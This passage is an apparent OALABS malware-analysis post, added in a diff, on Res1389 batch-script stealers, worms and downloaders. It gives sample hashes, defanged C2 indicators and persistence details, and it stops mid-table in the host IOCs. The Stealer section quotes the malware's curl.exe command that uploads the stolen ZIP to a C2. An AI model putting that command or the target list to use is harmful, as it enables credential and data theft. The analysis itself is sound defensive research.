@@ -1,0 +1,715 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="twitter:card" content="summary_large_image" /><!-- Begin Jekyll SEO tag v2.9.1 -->
+<title>Res1389 | OALABS Research</title>
+<meta name="generator" content="Jekyll v4.1.1" />
+<meta property="og:title" content="Res1389" />
+<meta property="og:locale" content="en_US" />
+<meta name="description" content="Batch scripts that steal, spread and download, packed as EXE files" />
+<meta name="twitter:description" property="og:description" content="Batch scripts that steal, spread and download, packed as EXE files" />
+<link rel="canonical" href="https://research.openanalysis.net/res1389/infostealer/worm/2026/12/31/res1389.html" />
+<meta property="og:url" content="https://research.openanalysis.net/res1389/infostealer/worm/2026/12/31/res1389.html" />
+<meta property="og:site_name" content="OALABS Research" />
+<meta property="og:type" content="article" />
+<meta property="article:published_time" content="2026-12-31T00:00:00+00:00" />
+<meta property="article:modified_time" content="2026-12-31T00:00:00+00:00" />
+<meta name="twitter:card" content="summary" />
+<meta name="twitter:title" content="Res1389" />
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"BlogPosting","dateModified":"2026-12-31T00:00:00+00:00","datePublished":"2026-12-31T00:00:00+00:00","description":"Batch scripts that steal, spread and download, packed as EXE files","headline":"Res1389","mainEntityOfPage":{"@type":"WebPage","@id":"https://research.openanalysis.net/res1389/infostealer/worm/2026/12/31/res1389.html"},"url":"https://research.openanalysis.net/res1389/infostealer/worm/2026/12/31/res1389.html"}</script>
+<!-- End Jekyll SEO tag -->
+<link rel="stylesheet" href="/assets/css/style.css"><link type="application/atom+xml" rel="alternate" href="https://research.openanalysis.net/feed.xml" title="OALABS Research" /><link rel="shortcut icon" type="image/x-icon" href="/images/favicon.ico"><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/Primer/15.2.0/primer.css" integrity="sha512-xTz2ys4coGAOz8vuV1NcQBkgVmKhsSEtjbqyMJbBHRplFuvKIUo6xhLHpAyPt9mfR6twHJgn9OgVLuqOvjeBhg==" crossorigin="anonymous" />
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.14.0/css/all.min.css" integrity="sha512-1PKOgIY59xJ8Co8+NE6FZ+LOAZKjy+KY8iq0G4B3CyeY6wYHN3yt9PW0XpSriVlkMXe40PTKnXrLnZ9+fkDaog==" crossorigin="anonymous" />
+
+<script>
+function wrap_img(fn) {
+    if (document.attachEvent ? document.readyState === "complete" : document.readyState !== "loading") {
+        var elements = document.querySelectorAll(".post img");
+        Array.prototype.forEach.call(elements, function(el, i) {
+            if (el.getAttribute("title") && (el.className != "emoji")) {
+                const caption = document.createElement('figcaption');
+                var node = document.createTextNode(el.getAttribute("title"));
+                caption.appendChild(node);
+                const wrapper = document.createElement('figure');
+                wrapper.className = 'image';
+                el.parentNode.insertBefore(wrapper, el);
+                el.parentNode.removeChild(el);
+                wrapper.appendChild(el);
+                wrapper.appendChild(caption);
+            }
+        });
+    } else { document.addEventListener('DOMContentLoaded', fn); }
+}
+window.onload = wrap_img;
+</script>
+
+<script>
+    document.addEventListener("DOMContentLoaded", function(){
+    // add link icon to anchor tags
+    var elem = document.querySelectorAll(".anchor-link")
+    elem.forEach(e => (e.innerHTML = '<i class="fas fa-link fa-xs"></i>'));
+    });
+</script>
+</head>
+<body><header class="site-header">
+
+  <div class="wrapper"><a class="site-title" rel="author" href="/">OALABS Research</a><nav class="site-nav">
+        <input type="checkbox" id="nav-trigger" class="nav-trigger" />
+        <label for="nav-trigger">
+          <span class="menu-icon">
+            <svg viewBox="0 0 18 15" width="18px" height="15px">
+              <path d="M18,1.484c0,0.82-0.665,1.484-1.484,1.484H1.484C0.665,2.969,0,2.304,0,1.484l0,0C0,0.665,0.665,0,1.484,0 h15.032C17.335,0,18,0.665,18,1.484L18,1.484z M18,7.516C18,8.335,17.335,9,16.516,9H1.484C0.665,9,0,8.335,0,7.516l0,0 c0-0.82,0.665-1.484,1.484-1.484h15.032C17.335,6.031,18,6.696,18,7.516L18,7.516z M18,13.516C18,14.335,17.335,15,16.516,15H1.484 C0.665,15,0,14.335,0,13.516l0,0c0-0.82,0.665-1.483,1.484-1.483h15.032C17.335,12.031,18,12.695,18,13.516L18,13.516z"/>
+            </svg>
+          </span>
+        </label>
+
+        <div class="trigger"><a class="page-link" href="/categories/">Tags</a></div>
+      </nav></div>
+</header>
+<main class="page-content" aria-label="Content">
+      <div class="wrapper">
+        <article class="post h-entry" itemscope itemtype="http://schema.org/BlogPosting">
+
+  <header class="post-header">
+    <h1 class="post-title p-name" itemprop="name headline">Res1389</h1><p class="page-description">Batch scripts that steal, spread and download, packed as EXE files</p><p class="post-meta post-meta-title"><time class="dt-published" datetime="2026-12-31T00:00:00+00:00" itemprop="datePublished">
+        Dec 31, 2026
+      </time>
+       • <span class="read-time" title="Estimated read time">
+    
+    
+      7 min read
+    
+</span></p>
+
+    
+      <p class="category-tags"><i class="fas fa-tags category-tags-icon"></i></i> 
+      
+        <a class="category-tags-link" href="/categories/#res1389">res1389</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#infostealer">infostealer</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#worm">worm</a>
+        
+      
+      </p>
+    
+
+    
+      
+        <div class="pb-5 d-flex flex-justify-left">
+            <div class="px-2">
+                <a href="https://www.youtube.com/c/OALabs" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-YouTube-FF0000" alt="Join us on YouTube">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://www.twitch.tv/oalabslive" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/twitch/status/oalabslive?style=social" alt="Join us on Twitch">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://discord.gg/cw4U3WHvpn" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-Join Our Discord-blueviolet" alt="Join Discord">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://www.patreon.com/oalabs" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-OALABS Patreon-FF424D" alt="Support us on Patreon">
+                </a>
+            </div>
+          <div class="px-2">
+
+    <a href="https://github.com/OALabs/research/tree/master/_notebooks/2026-12-31-res1389.ipynb" role="button" target="_blank">
+<img class="notebook-badge-image" src="/assets/badges/github.svg" alt="View On GitHub">
+    </a>
+</div>
+
+          
+          
+          
+        </div>
+      </header>
+
+  <div class="post-content e-content" itemprop="articleBody">
+    <ul id="toc" class="section-nav">
+<li class="toc-entry toc-h2"><a href="#Overview">Overview </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Name">Name </a></li>
+<li class="toc-entry toc-h3"><a href="#Delivery">Delivery </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h2"><a href="#Samples">Samples </a></li>
+<li class="toc-entry toc-h2"><a href="#Analysis">Analysis </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Bat-To-Exe-Converter">Bat To Exe Converter </a></li>
+<li class="toc-entry toc-h3"><a href="#Stealer">Stealer </a></li>
+<li class="toc-entry toc-h3"><a href="#Fake-exploits">Fake exploits </a></li>
+<li class="toc-entry toc-h3"><a href="#Worm">Worm </a></li>
+<li class="toc-entry toc-h3"><a href="#Downloader">Downloader </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h2"><a href="#IOCs">IOCs </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Network">Network </a></li>
+<li class="toc-entry toc-h3"><a href="#Host">Host </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h2"><a href="#References">References </a></li>
+</ul><!--
+#################################################
+### THIS FILE WAS AUTOGENERATED! DO NOT EDIT! ###
+#################################################
+# file to edit: _notebooks/2026-12-31-res1389.ipynb
+-->
+
+<div class="container" id="notebook-container">
+        
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Overview">
+<a class="anchor" href="#Overview" aria-hidden="true"><span class="octicon octicon-link"></span></a>Overview<a class="anchor-link" href="#Overview"> </a>
+</h2>
+<p>Res1389 is a set of Windows batch scripts by one Russian-speaking developer: a stealer, a worm and a downloader. The developer turns each script into an EXE with <a href="https://www.f2ko.de/en/b2e.php">Bat To Exe Converter</a>, a public tool. The stealer collects browser data, crypto wallets, password managers and documents and uploads them as one ZIP file. The worm installs the stealer and copies it to USB drives and network shares. We found no public reporting on it as of 2026-12-31.</p>
+<p>The files appeared between 2026-10-16 and 2026-12-31. Several scripts have errors that stop them from working.</p>
+<h3 id="Name">
+<a class="anchor" href="#Name" aria-hidden="true"><span class="octicon octicon-link"></span></a>Name<a class="anchor-link" href="#Name"> </a>
+</h3>
+<p>The name is the developer's. The stealer collects files in <code>%TEMP%\res1389_collect</code> and packs them as <code>res1389.zip</code>. One worm uses <code>res1389_collect</code> as its window title and describes itself in a comment as "res1389_collect — one-shot bat worm (2026)".</p>
+<h3 id="Delivery">
+<a class="anchor" href="#Delivery" aria-hidden="true"><span class="octicon octicon-link"></span></a>Delivery<a class="anchor-link" href="#Delivery"> </a>
+</h3>
+<p>Intelligence from our partners at the <a href="https://loaderinsight.agency/">Loader Insight Agency</a> (LIA) shows that <a href="https://loaderinsight.agency/?p=gcleaner">GCleaner</a> delivered three of the files:</p>
+<table>
+<thead>
+<tr>
+<th>Date</th>
+<th>File</th>
+<th>URL</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>2026-10-22</td>
+<td><code>213cd78f84309c2ea5470f737aae55db09d36a313175e0a0298501fd8372d4d9</code></td>
+<td><code>hxxp://91.92.242[.]236/service</code></td>
+</tr>
+<tr>
+<td>2026-10-24</td>
+<td><code>0a50445819a58e191e19493ce50126df63bf3b184f6790d939d931ae3467e09a</code></td>
+<td><code>hxxp://178.16.54[.]175/service</code></td>
+</tr>
+<tr>
+<td>2026-12-31</td>
+<td><code>15ae233d56396381d623203752e48b36f4a3ac3481e275bb10d9de6e381eb189</code></td>
+<td><code>hxxp://109.238.86[.]13/service</code></td>
+</tr>
+</tbody>
+</table>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Samples">
+<a class="anchor" href="#Samples" aria-hidden="true"><span class="octicon octicon-link"></span></a>Samples<a class="anchor-link" href="#Samples"> </a>
+</h2>
+<table>
+<thead>
+<tr>
+<th>SHA256</th>
+<th>Component</th>
+<th>Script name</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>15ae233d56396381d623203752e48b36f4a3ac3481e275bb10d9de6e381eb189</code></td>
+<td>Stealer</td>
+<td><code>ddddddd.bat</code></td>
+</tr>
+<tr>
+<td><code>22387bf1bd80fb80d3b7379d37219449f06b0e445c38eca17cd7edb8891c6aaa</code></td>
+<td>Stealer</td>
+<td><code>serty.bat</code></td>
+</tr>
+<tr>
+<td><code>4aa7501d040d73653c7d30078a16eb4dcb8d4ef2f3cfa13fb14bc6714c040cf3</code></td>
+<td>Stealer</td>
+<td><code>derty.bat</code></td>
+</tr>
+<tr>
+<td><code>65ca98d87f271b9d1e66ef82cd1d2af557217d520555ecf3657e5bcba619a596</code></td>
+<td>Stealer</td>
+<td><code>serty.bat</code></td>
+</tr>
+<tr>
+<td><code>9ccdc6c56a70d9e0aeb945d8d41bffc8129067ecde7dc6ff4a058477ba1599b4</code></td>
+<td>Stealer</td>
+<td><code>serty.bat</code></td>
+</tr>
+<tr>
+<td><code>9e0634b207d0a28d5654932094844f5e43b81e75ead8fa77bea73dd588760e47</code></td>
+<td>Stealer</td>
+<td><code>steel3.bat</code></td>
+</tr>
+<tr>
+<td><code>c2fff89ca9bb397ea9e07255f29aab365bca440ed2aeea97c39ee65722dc1db2</code></td>
+<td>Stealer</td>
+<td><code>serty.bat</code></td>
+</tr>
+<tr>
+<td><code>e44ce0ee245d5fe5d5447beb1b67fe597aab288ec4e630289bf35d3bba41e906</code></td>
+<td>Stealer</td>
+<td><code>derty.bat</code></td>
+</tr>
+<tr>
+<td><code>f589737b1c60c7faab20a03d26e01c28e93d01fd521c29ca52b8c9b289b3cead</code></td>
+<td>Stealer</td>
+<td><code>steel3.bat</code></td>
+</tr>
+<tr>
+<td><code>213cd78f84309c2ea5470f737aae55db09d36a313175e0a0298501fd8372d4d9</code></td>
+<td>Stealer with fake exploits</td>
+<td><code>connect3.bat</code></td>
+</tr>
+<tr>
+<td><code>9adfa051956345bebd75e923936d1dc372d12da9355bc4d2d1be242f9abaa442</code></td>
+<td>Stealer with fake exploits</td>
+<td><code>connect3.bat</code></td>
+</tr>
+<tr>
+<td><code>5ed3486f8822f80f3b1893deda5092d491055daf998c5ce0122ebddccddadef2</code></td>
+<td>Worm, BAT WORM v2.0</td>
+<td><code>ssssss.bat</code></td>
+</tr>
+<tr>
+<td><code>85bcbf83ecd1fe13048c0de8be5e2a5ea26d2905e8ba13aff1adabc9c93acbd4</code></td>
+<td>Worm, BAT WORM v2.2</td>
+<td><code>ssssss.bat</code></td>
+</tr>
+<tr>
+<td><code>9c6a60a7276d514d581ff712171d872c51c7f279bb1c807b899f07e2950caff8</code></td>
+<td>Worm, BAT WORM v3.3</td>
+<td><code>вввв.bat</code></td>
+</tr>
+<tr>
+<td><code>0a50445819a58e191e19493ce50126df63bf3b184f6790d939d931ae3467e09a</code></td>
+<td>Worm, IKE</td>
+<td><code>xsxs.bat</code></td>
+</tr>
+<tr>
+<td><code>068aea6c95e1dbf429ab3cb920d068ca8008a1402ae8534e3799864a02a454ed</code></td>
+<td>Worm, loader</td>
+<td><code>wert.bat</code></td>
+</tr>
+<tr>
+<td><code>163d6fc0db4d78ba1b41547fb82f2e91a5ba617cb2412cdfb668178344098abb</code></td>
+<td>Worm, loader</td>
+<td><code>werty2.bat</code></td>
+</tr>
+<tr>
+<td><code>3c3582c45051218b82d582226de023edbc2abb6047e2e871583083c365216e78</code></td>
+<td>Worm, loader</td>
+<td><code>werty.bat</code></td>
+</tr>
+<tr>
+<td><code>534ebdf58a431657deb5172be48be7533a8d7738349a3cec4e3cfd1c419c3698</code></td>
+<td>Worm, loader</td>
+<td><code>werty.bat</code></td>
+</tr>
+<tr>
+<td><code>881142eedbd1a1d8c3ac5bf22ca84776269bdd0f4234ebd0085d6685ddea2b32</code></td>
+<td>Worm, loader</td>
+<td><code>xxxx.bat</code></td>
+</tr>
+<tr>
+<td><code>a1718b978818464d93795b499cdd89ea74243eec26b58b0fbcac3a14e838b507</code></td>
+<td>Worm, loader</td>
+<td><code>werty.bat</code></td>
+</tr>
+<tr>
+<td><code>dd1a3b1d98d6569e19e33c9d1ec50f4e7449b6721071139d140c032d5c2e33dd</code></td>
+<td>Worm, loader</td>
+<td><code>werty.bat</code></td>
+</tr>
+<tr>
+<td><code>e5a3b920f4e6d195fea6368ae79fcbd096ef2033bec6ed56ec9a1d1dbbbd7d4a</code></td>
+<td>Worm, loader</td>
+<td><code>werty.bat</code></td>
+</tr>
+<tr>
+<td><code>e7d21b5613d5a984a4b396dcb5c6fd1f8bac764a53c125423c5eddae28530e8c</code></td>
+<td>Worm, loader</td>
+<td><code>werty.bat</code></td>
+</tr>
+<tr>
+<td><code>f6f6d5311b6eb8b1b30a762715008f25e879575e3c550f7cca5963ec3950ffe5</code></td>
+<td>Worm, loader</td>
+<td><code>wert.bat</code></td>
+</tr>
+<tr>
+<td><code>3687c6cb2e25e1cef406cbbfafb1e5311a447c49c86454985d782c9c2c76794f</code></td>
+<td>Worm, res1389_collect</td>
+<td><code>ssssss.bat</code></td>
+</tr>
+<tr>
+<td><code>7932d56a85c56ed462a8416a05deb2d6da19bb083d6276b260f55175a07f3db2</code></td>
+<td>Downloader</td>
+<td><code>лодырь.bat</code></td>
+</tr>
+<tr>
+<td><code>9349eff957d51d78d9bb6e50c563d8034e75dd3d61b2170362d239feaecceab8</code></td>
+<td>Downloader</td>
+<td><code>лодырь.bat</code></td>
+</tr>
+<tr>
+<td><code>a3d95aafd8a490be12f8e3da654c12d5b6804819e26957755ef190184fa4f45b</code></td>
+<td>Downloader</td>
+<td><code>лодырь.bat</code></td>
+</tr>
+<tr>
+<td><code>e3ebf674a573465671f14727800b7a54cc24936e2e7ebae52ef1dadc48a6ad93</code></td>
+<td>Downloader</td>
+<td><code>лодырь.bat</code></td>
+</tr>
+</tbody>
+</table>
+<p>The script names are mostly runs of neighbouring keys on the keyboard. <code>лодырь</code> is Russian for "loafer".</p>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Analysis">
+<a class="anchor" href="#Analysis" aria-hidden="true"><span class="octicon octicon-link"></span></a>Analysis<a class="anchor-link" href="#Analysis"> </a>
+</h2>
+<h3 id="Bat-To-Exe-Converter">
+<a class="anchor" href="#Bat-To-Exe-Converter" aria-hidden="true"><span class="octicon octicon-link"></span></a>Bat To Exe Converter<a class="anchor-link" href="#Bat-To-Exe-Converter"> </a>
+</h3>
+<p>The converter stores the script, its file name and its options as RCDATA resources. The resource names are uppercase hashes: 40 hex digits for the file name, 32 for the script and the options. All of them are encrypted with RC4. The key is the MD5 hash of 8 bytes in the <code>.data</code> section, written as uppercase hex. In these files, the 8 bytes are at RVA <code>0x1707C</code>. They are different in every file.</p>
+<p>This Python code decrypts a resource:</p>
+<div class="highlight"><pre><span></span><span class="kn">import</span> <span class="nn">hashlib</span>
+<span class="kn">from</span> <span class="nn">Crypto.Cipher</span> <span class="kn">import</span> <span class="n">ARC4</span>
+
+<span class="k">def</span> <span class="nf">decrypt</span><span class="p">(</span><span class="n">pe</span><span class="p">,</span> <span class="n">resource</span><span class="p">):</span>
+    <span class="n">key</span> <span class="o">=</span> <span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">pe</span><span class="o">.</span><span class="n">get_data</span><span class="p">(</span><span class="mh">0x1707C</span><span class="p">,</span> <span class="mi">8</span><span class="p">))</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">()</span><span class="o">.</span><span class="n">upper</span><span class="p">()</span><span class="o">.</span><span class="n">encode</span><span class="p">()</span>
+    <span class="k">return</span> <span class="n">ARC4</span><span class="o">.</span><span class="n">new</span><span class="p">(</span><span class="n">key</span><span class="p">)</span><span class="o">.</span><span class="n">decrypt</span><span class="p">(</span><span class="n">resource</span><span class="p">)</span>
+</pre></div>
+<p>The converter is not malicious. Harmless programs use it too.</p>
+<h3 id="Stealer">
+<a class="anchor" href="#Stealer" aria-hidden="true"><span class="octicon octicon-link"></span></a>Stealer<a class="anchor-link" href="#Stealer"> </a>
+</h3>
+<p>The stealer hides its console window and copies files to <code>%TEMP%\res1389_collect\work</code>. The builds differ in what they take:</p>
+<table>
+<thead>
+<tr>
+<th>Data</th>
+<th>Source</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Browsers</td>
+<td>Chrome, Edge, Brave, Opera, Vivaldi and Firefox: passwords, cookies, history and the storage of extensions</td>
+</tr>
+<tr>
+<td>Wallets</td>
+<td>Exodus, Electrum, Atomic Wallet, Trezor Suite, Ledger Live, Trust Wallet, Monero, Zcash, Bitcoin and others</td>
+</tr>
+<tr>
+<td>Password managers</td>
+<td>LastPass, 1Password, Bitwarden, KeePass and KeePassXC</td>
+</tr>
+<tr>
+<td>Messengers</td>
+<td>Telegram, Discord, WhatsApp and Signal</td>
+</tr>
+<tr>
+<td>Mail</td>
+<td>Thunderbird and Outlook</td>
+</tr>
+<tr>
+<td>Games</td>
+<td>Steam, Epic Games, Riot Games, Battle.net and EA</td>
+</tr>
+<tr>
+<td>System</td>
+<td>Wi-Fi passwords, saved RDP servers, <code>.ssh</code>, Git credentials</td>
+</tr>
+<tr>
+<td>Developer keys</td>
+<td>The folders <code>.aws</code> and <code>.claude</code>, and files and environment variables that contain <code>AKIA</code>, <code>ABSK</code> or <code>sk-ant</code> (AWS and Anthropic keys)</td>
+</tr>
+<tr>
+<td>Recovery phrases and private keys</td>
+<td>Text files with BIP39 words or with Bitcoin, Ethereum, Solana or Polkadot keys</td>
+</tr>
+<tr>
+<td>Documents</td>
+<td>Desktop, Downloads and Documents, files up to 50 MB</td>
+</tr>
+</tbody>
+</table>
+<p>One build also takes a screenshot and the clipboard, and collects credentials of Docker, Kubernetes, npm, Azure and Google Cloud.</p>
+<p>The stealer copies the encrypted browser databases and does not decrypt them. It also copies <code>Local State</code>, which holds the encrypted browser key. That key is protected with Windows DPAPI, and the stealer does not take the DPAPI keys that are needed to decrypt it on another computer. Firefox is different: <code>key4.db</code> and <code>logins.json</code> are enough to read the passwords if the user has set no primary password.</p>
+<p>The wallet list of the newest build ends with "CME Clearing House Inc. (again)", which is no wallet. Such a list looks like the output of a language model.</p>
+<p>The stealer packs everything into <code>C:\result\res1389.zip</code> and uploads it with <code>curl.exe</code>:</p>
+
+<pre><code>curl.exe -s -o NUL -X POST "%URL%" -H "Authorization: Bearer %TOKEN%" -F "file=@%ZIP%;type=application/zip"</code></pre>
+<p>The connection is plain HTTP. The access token is in the script. The stealer has no persistence.</p>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h3 id="Fake-exploits">
+<a class="anchor" href="#Fake-exploits" aria-hidden="true"><span class="octicon octicon-link"></span></a>Fake exploits<a class="anchor-link" href="#Fake-exploits"> </a>
+</h3>
+<p>Two builds combine three scripts: a scanner, an "attack" script and the stealer. The scanner lists Windows components and names vulnerabilities from 2026 that it assumes to be present. The attack script contains no exploits. For Message Queuing, for example, it writes the text <code>CRAFTED_PAYLOAD_OVERFLOW_2026</code> to a file, and for Hyper-V it restarts a service.</p>
+<p>In both builds, the stealer never runs:</p>
+<ul>
+<li>
+<code>213cd78f84309c2ea5470f737aae55db09d36a313175e0a0298501fd8372d4d9</code> starts itself three times, with <code>:part1</code>, <code>:part2</code> and <code>:part3</code> as arguments. The script never reads the argument, so every copy starts at the top and starts three more copies.</li>
+<li>
+<code>9adfa051956345bebd75e923936d1dc372d12da9355bc4d2d1be242f9abaa442</code> runs the scanner and then the attack script, which ends in an endless loop before the stealer.</li>
+</ul>
+<h3 id="Worm">
+<a class="anchor" href="#Worm" aria-hidden="true"><span class="octicon octicon-link"></span></a>Worm<a class="anchor-link" href="#Worm"> </a>
+</h3>
+<p>There are several versions. Most download a program, install it and spread it. The developer's comments call this program "стиллер" (stealer).</p>
+<p><strong>Loader worm.</strong> This is the most common version. It downloads the program with <code>certutil</code> or PowerShell and starts it. For persistence it uses the Run value <code>svchost_update</code> and, depending on the version, the Startup folder, a service and the scheduled task <code>WindowsUpdateHelper</code> or <code>WaaSMedicSvc</code>. It then copies the program to:</p>
+<ul>
+<li>USB drives, with a shortcut <code>Documents.lnk</code> that has a folder icon</li>
+<li>the <code>C$</code> share of the computers in the ARP table, where it creates the scheduled task <code>svchost_update</code>
+</li>
+<li>the folders of OneDrive, Dropbox, Google Drive and Box</li>
+</ul>
+<p>It also creates the Excel file <code>Report.xlsm</code> on the desktop, with the text "Click to open" and no macro. It saves the output of <code>cmdkey /list</code> in <code>%SystemRoot%\Temp\creds.txt</code> and does not upload it.</p>
+<p><strong>BAT WORM.</strong> The versions 2.0, 2.2 and 3.3 have this name in a comment. Version 2.0 installs no program. It sends a test file with the computer and user name to the C2 and spreads over USB drives and network shares. Versions 2.2 and 3.3 download a program and add many forms of persistence. They also contain code for network shares with a short password list, WinRM and WMI. This code never runs: after the check for USB drives, the script continues into the routine that infects a drive, and the <code>exit /b</code> at its end stops the script.</p>
+<p><strong>res1389_collect.</strong> This version sends the computer name, user name and IP address to the C2, tries to spread and deletes itself. It has no persistence.</p>
+<p><strong>IKE worm.</strong> The file <code>0a50445819a58e191e19493ce50126df63bf3b184f6790d939d931ae3467e09a</code> looks for computers in the local network that answer on UDP port 500 or 4500 (IKE, used for VPN) and is meant to send them a 4,084-byte packet. The command has <code>!TIP%</code> in place of <code>!TIP!</code>, so the command fails and the packet is never sent. The next step, a logon as <code>Administrator</code> with an empty password, runs only after the packet and is never reached.</p>
+<h3 id="Downloader">
+<a class="anchor" href="#Downloader" aria-hidden="true"><span class="octicon octicon-link"></span></a>Downloader<a class="anchor-link" href="#Downloader"> </a>
+</h3>
+<p>The downloader hides its window, downloads up to three programs to <code>%TEMP%</code> and starts them. The file names imitate Windows programs: <code>svchost_&lt;number&gt;.exe</code>, <code>msdtc_&lt;number&gt;.exe</code> and <code>spoolsv_&lt;number&gt;.exe</code>. The programs are on GitHub, and the scripts load them through <code>cdn.githubraw.com</code>. Only the first address is set. The other two contain the Russian placeholder "ВСТАВЬ_ТРЕТЬИЙ_URL" ("insert third URL"). A comment describes the script as "Обновление служебных модулей" ("update of service modules").</p>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="IOCs">
+<a class="anchor" href="#IOCs" aria-hidden="true"><span class="octicon octicon-link"></span></a>IOCs<a class="anchor-link" href="#IOCs"> </a>
+</h2>
+<h3 id="Network">
+<a class="anchor" href="#Network" aria-hidden="true"><span class="octicon octicon-link"></span></a>Network<a class="anchor-link" href="#Network"> </a>
+</h3>
+<table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>hxxp://45.145.12[.]49:8000/upload</code></td>
+<td>C2 for uploads</td>
+</tr>
+<tr>
+<td><code>hxxp://85.137.252[.]173:8000/upload</code></td>
+<td>C2 for uploads</td>
+</tr>
+<tr>
+<td><code>hxxp://93.152.212[.]127:8000/upload</code></td>
+<td>C2 for uploads</td>
+</tr>
+<tr>
+<td><code>hxxp://93.152.212[.]127:8080/mitext.exe</code></td>
+<td>Program for the worm</td>
+</tr>
+<tr>
+<td><code>hxxp://93.152.212[.]127:8080/svhost32.exe</code></td>
+<td>Program for the worm</td>
+</tr>
+<tr>
+<td><code>hxxps://cdn.githubraw[.]com/CourtOfficial/lqfmkjow/1ac396d26bd45268ac946ac74ad2bd3ae0e3e5ed/stelak.exe</code></td>
+<td>Program for the downloader</td>
+</tr>
+<tr>
+<td><code>hxxps://cdn.githubraw[.]com/CourtOfficial/lqfmkjow/4fe1500c663bffde8bd0c9279fa8cd1fe9ec6720/dertyu.exe</code></td>
+<td>Program for the worm</td>
+</tr>
+<tr>
+<td><code>hxxps://cdn.githubraw[.]com/CourtOfficial/lqfmkjow/5ed6fa3707c509a15b23b359a055b9b5806a0034/stiler.exe</code></td>
+<td>Program for the worm</td>
+</tr>
+<tr>
+<td><code>hxxps://cdn.githubraw[.]com/CourtOfficial/lqfmkjow/6a9ae7f398aa8c634d3d39c1517390fb74b2addb/worm89.exe</code></td>
+<td>Program for the downloader</td>
+</tr>
+<tr>
+<td><code>hxxps://cdn.githubraw[.]com/CourtOfficial/lqfmkjow/7bb448eb61f3137d2395f183984707e9c2344d9b/wertyu.exe</code></td>
+<td>Program for the downloader and the worm</td>
+</tr>
+<tr>
+<td><code>hxxps://cdn.githubraw[.]com/Shinedremuse/byibnflf/5ba1d1d0b954b9dbb698ac29430684802da9792f/ffff.exe</code></td>
+<td>Program for the worm</td>
+</tr>
+<tr>
+<td><code>hxxps://cdn.githubraw[.]com/Unitkyostretch/swlqevzu/1e67a97db2f08c97bca9e8a4fb6bfb311a3e983c/steel1313.exe</code></td>
+<td>Program for the downloader</td>
+</tr>
+</tbody>
+</table>
+<h3 id="Host">
+<a class="anchor" href="#Host" aria-hidden="true"><span class="octicon octicon-link"></span></a>Host<a class="anchor-link" href="#Host"> </a>
+</h3>
+<table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>%TEMP%\res1389_collect</code></td>
+<td>Working folder of the stealer and of one worm</td>
+</tr>
+<tr>
+<td><code>C:\result\res1389.zip</code></td>
+<td>Stolen data</td>
+</tr>
+<tr>
+<td><code>C:\Program Files\serta1389.txt</code></td>
+<td>Result of the scanner</td>
+</tr>
+<tr>
+<td><code>C:\Program Files\chk.sys</code></td>
+<td>Copy of the attack script</td>
+</tr>
+<tr>
+<td><code>%SystemRoot%\Temp\loader.log</code></td>
+<td>Log file of the loader worm</td>
+</tr>
+<tr>
+<td><code>%SystemRoot%\Temp\creds.txt</code></td>
+<td>Output of <code>cmdkey /list</code>
+</td>
+</tr>
+<tr>
+<td><code>%SystemRoot%\Temp\netmap.txt</code></td>
+<td>Output of <code>arp -a</code> and <code>ipconfig /all</code>
+</td>
+</tr>
+<tr>
+<td><code>%TEMP%\~dfmt</code></td>
+<td>Working folder of the IKE worm</td>
+</tr>
+<tr>
+<td><code>svchost_update</code></td>
+<td>Run value and remote scheduled task</td>
+</tr>
+<tr>
+<td>
+<code>WindowsUpdateHelper</code>, <code>WaaSMedicSvc</code>
+</td>
+<td>Scheduled tasks of the loader worm</td>
+</tr>
+<tr>
+<td>
+<code>SystemUpdate</code>, <code>SystemUpdate_Boot</code>
+</td>
+<td>Scheduled tasks of BAT WORM</td>
+</tr>
+<tr>
+<td>
+<code>WinSvcHealthCheck</code>, <code>WinUpdateSvc</code>
+</td>
+<td>Scheduled tasks of the IKE worm</td>
+</tr>
+<tr>
+<td><code>SvcHostUpd</code></td>
+<td>Run value of the IKE worm</td>
+</tr>
+<tr>
+<td>
